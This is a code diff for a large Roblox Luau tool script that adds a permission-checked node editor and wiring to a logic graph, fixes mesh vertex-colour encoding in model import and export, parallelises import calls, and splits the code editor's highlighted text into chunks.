+        return mouse.X >= topLeft.X and mouse.X <= topLeft.X + size.X
+            and mouse.Y >= topLeft.Y and mouse.Y <= topLeft.Y + size.Y
+    end
+    local function writeNodeInputs(part, ids)
+        local list = {}
+        for _, id in ipairs(ids) do
+            list[#list + 1] = tonumber(id) or id
+        end
+        local ok, json = pcall(function()
+            return HttpService:JSONEncode(list)
+        end)
+        if not ok then
+            return false, "could not encode input ids"
+        end
+        if #list == 0 then
+            part:SetAttribute("ClassId", nil)
+        else
+            part:SetAttribute("ClassId", json)
+        end
+        return true
+    end
+    local function writeNodeData(part, data)
+        local inserted = NS.getInserted(part)
+        if not inserted or not inserted:IsA("StringValue") then
+            return false, "block has no Inserted payload"
+        end
+        local ok, json = pcall(function()
+            return HttpService:JSONEncode(data)
+        end)
+        if not ok then
+            return false, "could not encode node data"
+        end
+        inserted.Value = json
+        return true
+    end
+    local function setWirePick(node)
+        if wirePick and wirePick._outline then
+            wirePick._outline.Color = Color3.fromRGB(225, 235, 255)
+        end
+        wirePick = node
+        if wirePick and wirePick._outline then
+            wirePick._outline.Color = Color3.fromRGB(255, 210, 120)
+        end
+    end
+    local function wireNodeTo(target)
+        if not graphEditMode then
+            return
+        end
+        local allowedNow, reasonNow = NS.hasBuildAccess()
+        if not allowedNow then
+            showEditToast("Editing is locked: needs btools or Admin rank or higher (" .. tostring(reasonNow) .. ").", false)
+            return
+        end
+        if wirePick == nil then
+            if type(target.outputSignalIds) ~= "table" or #target.outputSignalIds == 0 then
+                showEditToast("Wire: " .. target.part.Name .. " sends no signal to wire from.", false)
+                return
+            end
+            setWirePick(target)
+            showEditToast(("Wire: picked %s (output %s). Press W on the target node; press W on %s again to cancel."):format(
+                target.part.Name, tostring(target.outputSignalIds[1]), target.part.Name), true)
+            return
+        end
+        if wirePick == target then
+            setWirePick(nil)
+            showEditToast("Wire cancelled.", true)
+            return
+        end
+        local source = wirePick
+        setWirePick(nil)
+        local signalId = source.outputSignalIds and source.outputSignalIds[1]
+        if signalId == nil then
+            showEditToast("Wire: " .. source.part.Name .. " sends no signal.", false)
+            return
+        end
+        local ids = {}
+        local exists = false
+        for _, id in ipairs(NS.getClassIds(target.part)) do
+            if NS.signalKey(id) == NS.signalKey(signalId) then
+                exists = true
+            end
+            ids[#ids + 1] = id
+        end
+        if exists then
+            showEditToast("Wire: " .. target.part.Name .. " already listens to " .. tostring(signalId) .. ".", false)
+            return
+        end
+        ids[#ids + 1] = signalId
+        local inputOk, inputErr = writeNodeInputs(target.part, ids)
+        if not inputOk then
+            showEditToast("Wire failed: " .. tostring(inputErr), false)
+            return
+        end
+        showEditToast(("Wire: %s (signal %s) now feeds %s."):format(source.part.Name, tostring(signalId), target.part.Name), true)
+        refreshLogicGraph()
+    end
+    local function openNodeEditor(node)
+        local allowedNow, reasonNow = NS.hasBuildAccess()
+        if not allowedNow then
+            showEditToast("Editing is locked: needs btools or Admin rank or higher (" .. tostring(reasonNow) .. ").", false)
+            return
+        end
+        if nodeEditorPanel then
+            nodeEditorPanel:Destroy()
+            nodeEditorPanel = nil
+        end
+        local opcode = tonumber(node.data[1])
+        local panel = Instance.new("Frame")
+        nodeEditorPanel = panel
+        panel.Name = "NodeEditor"
+        panel.AnchorPoint = Vector2.new(0.5, 0.5)
+        panel.Position = UDim2.fromScale(0.5, 0.5)
+        local panelHeight = 40 + (opcode == 101 and 92 or 0) + 58 + 118 + 76
+        panel.Size = UDim2.fromOffset(460, panelHeight)
+        panel.BackgroundColor3 = Color3.fromRGB(24, 29, 41)
+        panel.BackgroundTransparency = 0.02
+        panel.BorderSizePixel = 0
+        panel.ZIndex = 80
+        panel.Parent = screen
+        local panelCorner = Instance.new("UICorner")
+        panelCorner.CornerRadius = UDim.new(0, 8)
+        panelCorner.Parent = panel
+        local panelStroke = Instance.new("UIStroke")
+        panelStroke.Color = Color3.fromRGB(70, 82, 105)
+        panelStroke.Thickness = 1
+        panelStroke.Transparency = 0.1
+        panelStroke.Parent = panel
+        local panelTitle = Instance.new("TextLabel")
+        panelTitle.Size = UDim2.new(1, -28, 0, 22)
+        panelTitle.Position = UDim2.fromOffset(14, 10)
+        panelTitle.BackgroundTransparency = 1
+        panelTitle.Text = "Edit " .. node.part.Name
+        panelTitle.TextColor3 = Color3.fromRGB(235, 240, 250)
+        panelTitle.Font = Enum.Font.GothamBold
+        panelTitle.TextSize = 14
+        panelTitle.TextXAlignment = Enum.TextXAlignment.Left
+        panelTitle.TextTruncate = Enum.TextTruncate.AtEnd
+        panelTitle.ZIndex = 81
+        panelTitle.Parent = panel
+        local function addFieldLabel(text, offsetY)
+            local label = Instance.new("TextLabel")
+            label.Size = UDim2.new(1, -28, 0, 16)
+            label.Position = UDim2.fromOffset(14, offsetY)
+            label.BackgroundTransparency = 1
+            label.Text = text
+            label.TextColor3 = Color3.fromRGB(170, 186, 210)
+            label.Font = Enum.Font.Gotham
+            label.TextSize = 11
+            label.TextXAlignment = Enum.TextXAlignment.Left
+            label.ZIndex = 81
+            label.Parent = panel
+            return label
+        end
+        local function addBox(text, offsetY, height, multiline)
+            local box = Instance.new("TextBox")
+            box.Position = UDim2.fromOffset(14, offsetY)
+            box.Size = UDim2.new(1, -28, 0, height)
+            box.BackgroundColor3 = Color3.fromRGB(16, 20, 29)
+            box.BorderSizePixel = 0
+            box.Text = text
+            box.TextColor3 = Color3.fromRGB(232, 238, 250)
+            box.PlaceholderColor3 = Color3.fromRGB(118, 130, 152)
+            box.Font = Enum.Font.Code
+            box.TextSize = 13
+            box.TextXAlignment = Enum.TextXAlignment.Left
+            box.TextYAlignment = Enum.TextYAlignment.Top
+            box.ClearTextOnFocus = false
+            if multiline then
+                box.MultiLine = true
+                box.TextWrapped = true
+            end
+            box.ZIndex = 81
+            box.Parent = panel
+            local boxCorner = Instance.new("UICorner")
+            boxCorner.CornerRadius = UDim.new(0, 5)
+            boxCorner.Parent = box
+            local boxStroke = Instance.new("UIStroke")
+            boxStroke.Color = Color3.fromRGB(70, 82, 105)
+            boxStroke.Thickness = 1
+            boxStroke.Transparency = 0.2
+            boxStroke.Parent = box
+            return box
+        end
+        local y = 40
+        local commandBox
+        if opcode == 101 then
+            addFieldLabel("Command text", y)
+            y += 20
+            commandBox = addBox(type(node.data[2]) == "string" and node.data[2] or "", y, 60, true)
+            y += 72
+        end
+        addFieldLabel("Input signal ids (wiring, comma separated)", y)
+        y += 20
+        local inputsBox = addBox(table.concat(NS.getClassIds(node.part), ", "), y, 28, false)
+        y += 38
+        addFieldLabel("Data JSON (block payload)", y)
+        y += 20
+        local encodeOk, dataText = pcall(function()
+            return HttpService:JSONEncode(node.data)
+        end)
+        local dataBox = addBox(encodeOk and type(dataText) == "string" and dataText or "[]", y, 106, true)
+        local status = Instance.new("TextLabel")
+        status.Size = UDim2.new(1, -28, 0, 18)
+        status.Position = UDim2.new(0, 14, 1, -62)
+        status.BackgroundTransparency = 1
+        status.Text = ""
+        status.TextColor3 = Color3.fromRGB(180, 245, 205)
+        status.Font = Enum.Font.Gotham
+        status.TextSize = 11
+        status.TextXAlignment = Enum.TextXAlignment.Left
+        status.TextTruncate = Enum.TextTruncate.AtEnd
+        status.ZIndex = 81
+        status.Parent = panel
+        local function setEditorStatus(text, ok)
+            status.Text = text
+            status.TextColor3 = ok == false and Color3.fromRGB(255, 186, 150) or Color3.fromRGB(180, 245, 205)
+        end
+        local function addPanelButton(text, offsetX, width, callback)
+            local button = Instance.new("TextButton")
+            button.Size = UDim2.fromOffset(width, 28)
+            button.Position = UDim2.new(1, offsetX, 1, -40)
+            button.BackgroundColor3 = Color3.fromRGB(34, 42, 58)
+            button.BorderSizePixel = 0
+            button.Text = text
+            button.TextColor3 = Color3.fromRGB(220, 228, 242)
+            button.Font = Enum.Font.Gotham
+            button.TextSize = 12
+            button.AutoButtonColor = false
+            button.ZIndex = 81
+            button.Parent = panel
+            local corner = Instance.new("UICorner")
+            corner.CornerRadius = UDim.new(0, 4)
+            corner.Parent = button
+            button.MouseEnter:Connect(function()
+                button.BackgroundColor3 = Color3.fromRGB(46, 60, 84)
+            end)
+            button.MouseLeave:Connect(function()
+                button.BackgroundColor3 = Color3.fromRGB(34, 42, 58)
+            end)
+            button.Activated:Connect(callback)
+            return button
+        end
+        addPanelButton("Cancel", -70, 56, function()
+            panel:Destroy()
+            nodeEditorPanel = nil
+        end)
+        addPanelButton("Clear inputs", -156, 80, function()
+            inputsBox.Text = ""
+            setEditorStatus("Box cleared; press Save to remove every input wire from this block.", true)
+        end)
+        addPanelButton("Save", -224, 62, function()
+            local okNow, reasonNow = NS.hasBuildAccess()
+            if not okNow then
+                setEditorStatus("Locked: " .. tostring(reasonNow), false)
+                return
+            end
+            local decodeOk, data = pcall(function()
+                return HttpService:JSONDecode(dataBox.Text)
+            end)
+            if not decodeOk or type(data) ~= "table" then
+                setEditorStatus("Data JSON must decode to a JSON array, for example [101,\";speed me 50\"].", false)
+                return
+            end
+            local originalCommand = type(node.data[2]) == "string" and node.data[2] or ""
+            if commandBox and tonumber(node.data[1]) == 101 and commandBox.Text ~= originalCommand then
+                data[2] = commandBox.Text
+            end
+            local ids = {}
+            for token in inputsBox.Text:gmatch("%d+") do
+                ids[#ids + 1] = token
+            end
+            local inputOk, inputErr = writeNodeInputs(node.part, ids)
+            if not inputOk then
+                setEditorStatus("Inputs: " .. tostring(inputErr), false)
+                return
+            end
+            local dataOk, dataErr = writeNodeData(node.part, data)
+            if not dataOk then
+                setEditorStatus("Data: " .. tostring(dataErr), false)
+                return
+            end
+            panel:Destroy()
+            nodeEditorPanel = nil
+            showEditToast("Saved " .. node.part.Name .. "; graph refreshed.", true)
+            refreshLogicGraph()
+        end)
+        addPanelButton("Reset", -280, 56, function()
+            if commandBox and tonumber(node.data[1]) == 101 then
+                commandBox.Text = type(node.data[2]) == "string" and node.data[2] or ""
+            end
+            inputsBox.Text = table.concat(NS.getClassIds(node.part), ", ")
+            local resetEncodeOk, resetDataText = pcall(function()
+                return HttpService:JSONEncode(node.data)
+            end)
+            if resetEncodeOk and type(resetDataText) == "string" then
+                dataBox.Text = resetDataText
+            end
+            setEditorStatus("Boxes reset to the block's current data.", true)
+        end)
+    end
     for index, node in ipairs(graphNodes) do
         local nodeFrame = Instance.new("Frame")
         nodeFrame.AnchorPoint = Vector2.new(0.5, 0.5)
@@ -7731,6 +8688,7 @@ function NS.openLogicGraph()
         outline.Transparency = 0.15
         outline.Thickness = 2
         outline.Parent = nodeFrame
+        node._outline = outline
         local opcode = tonumber(node.data[1])
         local nameLabel = Instance.new("TextLabel")
         nameLabel.Size = UDim2.new(1, -10, 0, 24)
@@ -7802,6 +8760,18 @@ function NS.openLogicGraph()
         teleportButton.Activated:Connect(function()
             teleportToNode(node)
         end)
+        if graphEditMode then
+            local editNodeButton = makeNodeButton("✎", -78, 11)
+            editNodeButton.Name = "NodeEdit"
+            editNodeButton.Activated:Connect(function()
+                openNodeEditor(node)
+            end)
+            local wireNodeButton = makeNodeButton("W", -97, 9)
+            wireNodeButton.Name = "NodeWire"
+            wireNodeButton.Activated:Connect(function()
+                wireNodeTo(node)
+            end)
+        end
         -- Any block that feeds at least one signal gets a details button, not
         -- just prompts and sequencers.
         local hasOutput = type(node.outputSignalIds) == "table" and #node.outputSignalIds > 0
@@ -7844,7 +8814,7 @@ function NS.openLogicGraph()
         -- Long commands get a chevron that grows the node to show every line.
         local expandButton
         if opcode == 101 and (detailLineCount or 0) > 5 then
-            expandButton = makeNodeButton("▼", -78, 10)
+            expandButton = makeNodeButton("▼", graphEditMode and -116 or -78, 10)
             expandButton.Name = "NodeExpand"
             local expanded = false
             expandButton.Activated:Connect(function()
@@ -8211,7 +9181,7 @@ function NS.openLogicGraph()
             local topLeft, size = viewport.AbsolutePosition, viewport.AbsoluteSize
             if mouse.X >= topLeft.X and mouse.X <= topLeft.X + size.X
                 and mouse.Y >= topLeft.Y and mouse.Y <= topLeft.Y + size.Y
-                and not pointerInVacantPanel() and not pointerInFireWindow() and not pointerInLuauPanel() and not pointerInGraphJsonPanel() and not pointerInGraphImportPanel() then
+                and not pointerInVacantPanel() and not pointerInFireWindow() and not pointerInLuauPanel() and not pointerInGraphJsonPanel() and not pointerInGraphImportPanel() and not pointerInNodeEditor() then
                 dragging = true
                 dragStart = input.Position
                 contentStart = content.Position
@@ -8251,14 +9221,11 @@ function NS.openLogicGraph()
             local topLeft, size = viewport.AbsolutePosition, viewport.AbsoluteSize
             if mouse.X >= topLeft.X and mouse.X <= topLeft.X + size.X
                 and mouse.Y >= topLeft.Y and mouse.Y <= topLeft.Y + size.Y
-                and not pointerInVacantPanel() and not pointerInFireWindow() and not pointerInLuauPanel() and not pointerInGraphJsonPanel() and not pointerInGraphImportPanel() then
+                and not pointerInVacantPanel() and not pointerInFireWindow() and not pointerInLuauPanel() and not pointerInGraphJsonPanel() and not pointerInGraphImportPanel() and not pointerInNodeEditor() then
                 local oldScale = scale.Scale
                 local newScale = math.clamp(oldScale * (input.Position.Z > 0 and 1.15 or 1 / 1.15), 0.08, 8)
                 local cursorX, cursorY = mouse.X - topLeft.X, mouse.Y - topLeft.Y
-                local offsetX, offsetY = content.Position.X.Offset, content.Position.Y.Offset
-                content.Position = UDim2.fromOffset(cursorX - (cursorX - offsetX) * newScale / oldScale,
-                    cursorY - (cursorY - offsetY) * newScale / oldScale)
-                scale.Scale = newScale
+                setGraphZoom(newScale, cursorX, cursorY)
             end
         end
     end)
@@ -8270,9 +9237,6 @@ function NS.openLogicGraph()
 		end
 		if UserInputService.TouchEnabled and not UserInputService.MouseEnabled then
 			if input.UserInputType == Enum.UserInputType.Touch then
-				if handle.TouchPanActive then
-					handle.TouchPanActive = false
-				end
 				if dragging then
 					dragging = false
 					movingWindow = false
@@ -8767,7 +9731,7 @@ VisualsTab:CreateToggle({
         visualsFrozen = enabled
         if not enabled then
             partsDirty = true
-            scheduleVisualRefresh()
+            NS.scheduleVisualRefresh()
         end
     end,
 })
@@ -9687,6 +10651,36 @@ local function modelDecodeColor(data, fallback)
     end
     return fallback or Color3.new(1, 1, 1)
 end
+-- SpecialMesh.VertexColor is a Vector3, not a Color3. Assigning a Color3
+-- throws, which aborted SyncMesh1 before MeshType and MeshId were set and
+-- left every imported mesh as the default SpecialMesh (a Head). Saved files
+-- keep the 0-255 triple, so old {255, 255, 255} entries still decode as white.
+local function modelEncodeVertexColor(value)
+    if typeof(value) == "Vector3" then
+        return {
+            math.round(math.clamp(value.X, 0, 1) * 255),
+            math.round(math.clamp(value.Y, 0, 1) * 255),
+            math.round(math.clamp(value.Z, 0, 1) * 255),
+        }
+    end
+    if typeof(value) == "Color3" then
+        return modelEncodeColor(value)
+    end
+    return {255, 255, 255}
+end
+local function modelDecodeVertexColor(data, fallback)
+    if type(data) == "table" and #data >= 3 then
+        local x = tonumber(data[1]) or 255
+        local y = tonumber(data[2]) or 255
+        local z = tonumber(data[3]) or 255
+        return Vector3.new(
+            math.clamp(x / 255, 0, 1),
+            math.clamp(y / 255, 0, 1),
+            math.clamp(z / 255, 0, 1)
+        )
+    end
+    return fallback or Vector3.new(1, 1, 1)
+end
 local function modelEncodeVector(vector)
     return {vector.X, vector.Y, vector.Z}
 end
@@ -10140,7 +11134,7 @@ local function rbxmBuildPartInstance(entry)
         rbxmSet(mesh, "TextureId", RBXM_TYPE.String, tostring(entry.mesh.textureId or ""))
         rbxmSet(mesh, "Scale", RBXM_TYPE.Vector3, modelDecodeVector(entry.mesh.scale, Vector3.new(1, 1, 1)))
         rbxmSet(mesh, "Offset", RBXM_TYPE.Vector3, modelDecodeVector(entry.mesh.offset, Vector3.new()))
-        rbxmSet(mesh, "VertexColor", RBXM_TYPE.Color3, modelDecodeColor(entry.mesh.vertexColor))
+        rbxmSet(mesh, "VertexColor", RBXM_TYPE.Vector3, modelDecodeVertexColor(entry.mesh.vertexColor))
         mesh.parent = instance
         instance.children[#instance.children + 1] = mesh
     end
@@ -10890,7 +11884,7 @@ local function rbxmEntryFromInstance(instance)
                 textureId = tostring(rbxmProp(child, "TextureId", "TextureID") or ""),
                 scale = modelEncodeVector(rbxmProp(child, "Scale") or Vector3.new(1, 1, 1)),
                 offset = modelEncodeVector(rbxmProp(child, "Offset") or Vector3.new()),
-                vertexColor = modelEncodeColor(rbxmProp(child, "VertexColor") or Color3.new(1, 1, 1)),
+                vertexColor = modelEncodeVertexColor(rbxmProp(child, "VertexColor") or Vector3.new(1, 1, 1)),
             }
         elseif childClass == "SpecialMesh" and className == "MeshPart" then
             -- A MeshPart carries a SpecialMesh child it builds itself. Its MeshId
@@ -11082,7 +12076,7 @@ local function modelEncodePart(part)
                 textureId = tostring(child.TextureId or ""),
                 scale = modelEncodeVector(child.Scale),
                 offset = modelEncodeVector(child.Offset),
-                vertexColor = modelEncodeColor(child.VertexColor),
+                vertexColor = modelEncodeVertexColor(child.VertexColor),
             }
         end
     end
@@ -11272,7 +12266,7 @@ local function modelBuildLocalPart(entry, offset)
         mesh.TextureId = tostring(entry.mesh.textureId or "")
         mesh.Scale = modelDecodeVector(entry.mesh.scale, Vector3.new(1, 1, 1))
         mesh.Offset = modelDecodeVector(entry.mesh.offset, Vector3.new())
-        mesh.VertexColor = modelDecodeColor(entry.mesh.vertexColor)
+        mesh.VertexColor = modelDecodeVertexColor(entry.mesh.vertexColor)
         mesh.Parent = part
     end
     for _, light in ipairs(entry.lights or {}) do
@@ -11484,7 +12478,9 @@ local function importModelFileImpl(path, offset, progress, options)
     -- Round trips dominate an import. Creation is the only per-part call left;
     -- names group by value, and every list-based remote below carries a chunk.
     local PROPERTY_BATCH = 96
-    local CREATE_WORKERS = 16
+    local CREATE_WORKERS = 32
+    local CHUNK_WORKERS = 8
+    local NAME_WORKERS = 8
     local placed = {}
     local partsOnly = {}
     local pending = {}
@@ -11590,11 +12586,17 @@ local function importModelFileImpl(path, offset, progress, options)
                     end
                     group[#group + 1] = item.part
                 end
+                local jobs = {}
                 for _, name in ipairs(order) do
+                    jobs[#jobs + 1] = {parts = groups[name], name = name}
+                end
+                -- A slice with many unique names used to pay one round trip per
+                -- name; send several names at the same time instead.
+                modelParallelEach(jobs, NAME_WORKERS, function(job)
                     -- A failed SetName1 must still count as finished, or the
                     -- wait-for-names loop below could spin forever.
-                    pcall(modelInvoke, "SetName1", groups[name], name)
-                end
+                    pcall(modelInvoke, "SetName1", job.parts, job.name)
+                end)
                 named = named + (last - first + 1)
             end
         end
@@ -11711,7 +12713,7 @@ local function importModelFileImpl(path, offset, progress, options)
                 MeshType = meshType,
                 Scale = modelDecodeVector(entry.mesh.scale, Vector3.new(1, 1, 1)),
                 Offset = modelDecodeVector(entry.mesh.offset, Vector3.new()),
-                VertexColor = modelDecodeColor(entry.mesh.vertexColor),
+                VertexColor = modelDecodeVertexColor(entry.mesh.vertexColor),
             }
         end
         for _, decoration in ipairs(entry.decorations or {}) do
@@ -11759,15 +12761,30 @@ local function importModelFileImpl(path, offset, progress, options)
     end
     -- The create calls return what they made, but every sync addresses the
     -- part, so a whole chunk only needs one call in each direction.
+    -- Chunks of one action touch different parts, so several of them can stay
+    -- in flight together; a plain loop paid one round trip per chunk. Calls
+    -- between different actions still run in the order below.
     local function sendChunked(action, descriptors, size)
-        for _, chunk in ipairs(chunksOf(descriptors, size)) do
-            modelInvoke(action, chunk)
+        local chunks = chunksOf(descriptors, size)
+        if #chunks == 0 then
+            return
         end
+        if #chunks == 1 then
+            modelInvoke(action, chunks[1])
+            return
+        end
+        modelParallelEach(chunks, CHUNK_WORKERS, function(chunk)
+            modelInvoke(action, chunk)
+        end)
     end
     -- If a handler ever answers a chunk with fewer results than it was given,
     -- the entries it skipped are created one at a time instead of vanishing.
     local function sendCreateChunks(action, descriptors, size)
-        for _, chunk in ipairs(chunksOf(descriptors, size)) do
+        local chunks = chunksOf(descriptors, size)
+        if #chunks == 0 then
+            return
+        end
+        local function sendOne(chunk)
             local made = modelInvoke(action, chunk)
             if type(made) == "table" and #made > 0 and #made < #chunk then
                 for index = #made + 1, #chunk do
@@ -11775,6 +12792,11 @@ local function importModelFileImpl(path, offset, progress, options)
                 end
             end
         end
+        if #chunks == 1 then
+            sendOne(chunks[1])
+            return
+        end
+        modelParallelEach(chunks, CHUNK_WORKERS, sendOne)
     end
     sendCreateChunks("CreateMeshes1", meshCreates, SUB_BATCH)
     sendCreateChunks("CreateDecorations1", decorationCreates, SUB_BATCH)
@@ -11807,7 +12829,7 @@ local function importModelFileImpl(path, offset, progress, options)
             end
         end
     end
-    modelParallelEach(litParts, 8, finalizeLights)
+    modelParallelEach(litParts, 16, finalizeLights)
     local model = modelInvoke("CreateGroup1", "Model", workspace, partsOnly)
     if model then
         modelInvoke("SetName1", {model}, "Imported " .. os.date("%H:%M:%S"))
@@ -12772,7 +13794,6 @@ if type(masInterpreter) == "table" then
     end
         masInterpreter.openGraph = NS.openLogicGraph
     masInterpreter.refreshGraph = refreshLogicGraph
-end
 end
 NS.setupModelTab()
 -- ==========================================================================
@@ -13895,7 +14916,8 @@ function NS.setupEditorTab()
     end
     -- Forward declarations: the controls below close over these names, and the
     -- implementations follow after the panel has been assembled.
-    local refreshTabs, refreshFileList, setStatus, updateChrome, updateEditorLayout
+    local refreshTabs, refreshFileList, setStatus, updateChrome, updateEditorLayout, showEditorInfo
+    local editorInfoShown = false
     local applyHighlight, scheduleHighlight, updateCaret, updateSelection
     local showBuffer, openFile, closeBuffer, saveActive, saveAs, newBuffer, newFolder
     local renameSelection, deleteSelection, goToPath, checkSyntax, runActive, execSnippet, updateEditorPaths
@@ -14348,25 +15370,225 @@ function NS.setupEditorTab()
         ZIndex = 7,
         Parent = content,
     })
-    codeLayer = make("TextLabel", {
+    -- Roblox draws at most 16,384 glyphs in one TextLabel, counted from its
+    -- first character, so a single label cut long files off at that point.
+    -- This frame holds stacked chunk labels that each stay under the limit.
+    codeLayer = make("Frame", {
         Name = "CodeHighlight",
         BackgroundTransparency = 1,
-        Text = "",
-        RichText = true,
-        Font = CODE_FONT,
-        TextSize = 14,
-        TextXAlignment = Enum.TextXAlignment.Left,
-        TextYAlignment = Enum.TextYAlignment.Top,
-        TextWrapped = false,
-        TextColor3 = TEXT,
         ClipsDescendants = true,
-        Active = false,
-        Selectable = false,
         Position = UDim2.new(0, 50, 0, 8),
         Size = UDim2.new(1, -50, 0, 304),
         ZIndex = 6,
         Parent = content,
     })
+    local CODE_CHUNK_GLYPHS = 15000
+    local CODE_CHUNK_RAW = 120000
+    local codeChunkLabels = {}
+    local codeChunkRows = {}
+    -- Splits RichText into chunks of whole lines. Tags are never cut in half:
+    -- colours are tracked per run and wrapped again inside each chunk.
+    local function splitCodeChunks(richText)
+        local runs = {}
+        local index = 1
+        local length = #richText
+        local color = nil
+        while index <= length do
+            if string.sub(richText, index, index) == "<" then
+                local tag = string.match(richText, '^<font color="[^"]*">', index)
+                if tag then
+                    color = string.match(tag, '"(.-)"')
+                    index = index + #tag
+                elseif string.sub(richText, index, index + 6) == "</font>" then
+                    color = nil
+                    index = index + 7
+                else
+                    runs[#runs + 1] = { text = "<", color = color }
+                    index = index + 1
+                end
+            else
+                local nextTag = string.find(richText, "<", index, true) or length + 1
+                runs[#runs + 1] = { text = string.sub(richText, index, nextTag - 1), color = color }
+                index = nextTag
+            end
+        end
+        local function wrap(text, runColor)
+            if runColor then
+                return '<font color="' .. runColor .. '">' .. text .. "</font>"
+            end
+            return text
+        end
+        local chunks = {}
+        local parts = {}
+        local glyphs = 0
+        local rawSize = 0
+        local newlines = 0
+        local endsWithNewline = false
+        local startRow = 0
+        local row = 0
+        local function append(text, runColor)
+            if text == "" then
+                return
+            end
+            if glyphs == 0 then
+                startRow = row
+            end
+            local wrapped = wrap(text, runColor)
+            parts[#parts + 1] = wrapped
+            rawSize = rawSize + #wrapped
+            glyphs = glyphs + #text
+            local _, count = string.gsub(text, "\n", "")
+            newlines = newlines + count
+            endsWithNewline = string.sub(text, -1) == "\n"
+        end
+        local function flush()
+            if glyphs == 0 then
+                return
+            end
+            -- A chunk that does not end on a newline still occupies its last row.
+            local rows = newlines + (endsWithNewline and 0 or 1)
+            rows = math.max(rows, 1)
+            chunks[#chunks + 1] = {
+                text = table.concat(parts),
+                startRow = startRow,
+                rows = rows,
+            }
+            row = startRow + rows
+            parts = {}
+            glyphs = 0
+            rawSize = 0
+            newlines = 0
+            endsWithNewline = false
+        end
+        for _, run in ipairs(runs) do
+            local text = run.text
+            local at = 1
+            local size = #text
+            while at <= size do
+                local nl = string.find(text, "\n", at, true)
+                local stop = nl or size
+                local piece = string.sub(text, at, stop)
+                at = stop + 1
+                while #piece > 0 do
+                    local room = CODE_CHUNK_GLYPHS - glyphs
+                    local rawRoom = CODE_CHUNK_RAW - rawSize
+                    local wrappedPiece = #piece + (run.color and 29 or 0)
+                    if #piece <= room and wrappedPiece <= rawRoom then
+                        append(piece, run.color)
+                        piece = ""
+                    else
+                        -- Break at the last newline that fits, so every chunk
+                        -- starts on a line boundary.
+                        local cutAt = 0
+                        for k = math.min(room, #piece), 1, -1 do
+                            if string.byte(piece, k) == 10 then
+                                cutAt = k
+                                break
+                            end
+                        end
+                        if cutAt > 0 then
+                            append(string.sub(piece, 1, cutAt), run.color)
+                            flush()
+                            piece = string.sub(piece, cutAt + 1)
+                        elseif glyphs > 0 then
+                            -- Start a fresh chunk for a line that does not fit.
+                            flush()
+                        else
+                            -- One line is longer than a whole chunk: hard cut.
+                            append(string.sub(piece, 1, CODE_CHUNK_GLYPHS), run.color)
+                            flush()
+                            piece = string.sub(piece, CODE_CHUNK_GLYPHS + 1)
+                        end
+                    end
+                end
+            end
+        end
+        flush()
+        return chunks
+    end
+    local function layoutCodeChunks()
+        for chunkIndex, label in ipairs(codeChunkLabels) do
+            local info = codeChunkRows[chunkIndex]
+            if info then
+                label.Position = UDim2.new(0, 0, 0, info.startRow * LINE_HEIGHT)
+                label.Size = UDim2.new(1, 0, 0, info.rows * LINE_HEIGHT)
+            end
+        end
+    end
+    local function setCodeText(richText)
+        local chunks = splitCodeChunks(richText or "")
+        for chunkIndex, chunk in ipairs(chunks) do
+            local label = codeChunkLabels[chunkIndex]
+            if not label then
+                label = make("TextLabel", {
+                    Name = "CodeChunk" .. tostring(chunkIndex),
+                    BackgroundTransparency = 1,
+                    RichText = true,
+                    Font = CODE_FONT,
+                    TextSize = 14,
+                    TextXAlignment = Enum.TextXAlignment.Left,
+                    TextYAlignment = Enum.TextYAlignment.Top,
+                    TextWrapped = false,
+                    TextColor3 = TEXT,
+                    Active = false,
+                    Selectable = false,
+                    ZIndex = 6,
+                    Size = UDim2.new(1, 0, 0, 0),
+                    Parent = codeLayer,
+                })
+                codeChunkLabels[chunkIndex] = label
+            end
+            label.Text = chunk.text
+            label.Visible = true
+            codeChunkRows[chunkIndex] = { startRow = chunk.startRow, rows = chunk.rows }
+        end
+        for chunkIndex = #chunks + 1, #codeChunkLabels do
+            codeChunkLabels[chunkIndex].Visible = false
+            codeChunkRows[chunkIndex] = nil
+        end
+        layoutCodeChunks()
+    end
+    -- Font.Code does not always advance one row every 14 px, and the error is
+    -- proportional to the line number: on a large file the selection bands and
+    -- caret drifted down away from the glyphs. Measure the real row pitch once
+    -- with an off-screen probe and use it for bands, caret, gutter height and
+    -- scrolling, so all of them step exactly like the painted text.
+    local function measureLinePitch()
+        local probe = Instance.new("TextLabel")
+        probe.BackgroundTransparency = 1
+        probe.TextTransparency = 1
+        probe.Font = CODE_FONT
+        probe.TextSize = 14
+        probe.RichText = true
+        probe.TextWrapped = false
+        probe.TextXAlignment = Enum.TextXAlignment.Left
+        probe.TextYAlignment = Enum.TextYAlignment.Top
+        probe.Size = UDim2.new(0, 2000, 0, 0)
+        probe.Position = UDim2.new(0, -4000, 0, -4000)
+        probe.Text = "A" .. string.rep("\nA", 199)
+        probe.Parent = panel
+        local ok, bounds = pcall(function()
+            return probe.TextBounds
+        end)
+        local height = ok and bounds and bounds.Y or 0
+        probe:Destroy()
+        if height and height > 0 then
+            return height / 200
+        end
+        return nil
+    end
+    local measuredPitch = measureLinePitch()
+    if measuredPitch and measuredPitch > 4 and measuredPitch < 40 then
+        LINE_HEIGHT = measuredPitch
+    else
+        task.defer(function()
+            local retryPitch = measureLinePitch()
+            if not unloaded and retryPitch and retryPitch > 4 and retryPitch < 40 then
+                LINE_HEIGHT = retryPitch
+                updateEditorLayout()
+            end
+        end)
+    end
     ----------------------------------------------------------------
     -- Status bar
     ----------------------------------------------------------------
@@ -14818,12 +16040,66 @@ function NS.setupEditorTab()
                 child:Destroy()
             end
         end
+        -- Fixed Info tab first, before the open files.
+        do
+            local row = make("Frame", {
+                Name = "EditorTabRow",
+                Size = UDim2.new(0, 88, 1, 0),
+                BackgroundColor3 = editorInfoShown and PANEL_SOFT or PANEL_BG,
+                BorderSizePixel = 0,
+                LayoutOrder = 0,
+                Parent = tabsScroll,
+            })
+            row.ClipsDescendants = true
+            make("Frame", {
+                Size = UDim2.new(0, 1, 1, 0),
+                Position = UDim2.new(1, -1, 0, 0),
+                BackgroundColor3 = BORDER,
+                BackgroundTransparency = 0.55,
+                BorderSizePixel = 0,
+                Parent = row,
+            })
+            if editorInfoShown then
+                make("Frame", {
+                    Size = UDim2.new(1, 0, 0, 2),
+                    Position = UDim2.new(0, 0, 1, -2),
+                    BackgroundColor3 = ACCENT,
+                    BorderSizePixel = 0,
+                    Parent = row,
+                })
+            end
+            local hit = make("TextButton", {
+                Text = "  Info",
+                AutoButtonColor = false,
+                BackgroundTransparency = 1,
+                BorderSizePixel = 0,
+                Font = editorInfoShown and UI_FONT_BOLD or UI_FONT,
+                TextSize = 10,
+                TextColor3 = editorInfoShown and TEXT or MUTED,
